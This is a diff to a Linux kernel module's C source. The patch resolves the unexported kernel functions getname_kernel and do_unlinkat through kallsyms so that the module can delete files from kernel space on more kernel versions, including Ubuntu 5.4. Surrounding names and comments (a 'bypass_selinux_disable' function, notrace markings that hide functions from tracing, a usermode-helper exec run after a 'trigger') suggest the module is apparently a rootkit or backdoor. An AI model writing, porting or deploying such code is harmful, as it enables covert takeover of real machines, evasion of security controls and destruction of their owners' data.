@@ -122,20 +122,26 @@ notrace static int bypass_selinux_disable(void)
 notrace static void nch_unlink_file(const char *path)
 {
     static int (*do_unlink_fn)(int dfd, struct filename *name);
+    /* getname_kernel() is not exported on some kernels (e.g. Ubuntu 5.4);
+     * resolve dynamically via kallsyms. */
+    static struct filename *(*getname_kernel_fn)(const char *);
 
     if (!do_unlink_fn)
         do_unlink_fn = (int (*)(int, struct filename *))
             resolve_sym("do_unlinkat");
-            if (do_unlink_fn) {
-            struct filename *nm = getname_kernel(path);
-            if (!IS_ERR(nm)) {
-                /* v7 fix: do_unlinkat() consumes (putname's) the filename
-                 * on 6.1 — adding __putname() here double-freed the
-                 * names_cache object and BUGged kmem_cache_free in the
-                 * workqueue right after every trigger. */
-                do_unlink_fn(AT_FDCWD, nm);
-            }
+    if (!getname_kernel_fn)
+        getname_kernel_fn = (struct filename *(*)(const char *))
+            resolve_sym("getname_kernel");
+    if (do_unlink_fn && getname_kernel_fn) {
+        struct filename *nm = getname_kernel_fn(path);
+        if (!IS_ERR(nm)) {
+            /* v7 fix: do_unlinkat() consumes (putname's) the filename
+             * on 6.1 — adding __putname() here double-freed the
+             * names_cache object and BUGged kmem_cache_free in the
+             * workqueue right after every trigger. */
+            do_unlink_fn(AT_FDCWD, nm);
         }
+    }
 }
 
 /* v7 fix (6.1): argv/envp MUST outlive the UMH work item. With UMH_NO_WAIT the exec runs in a
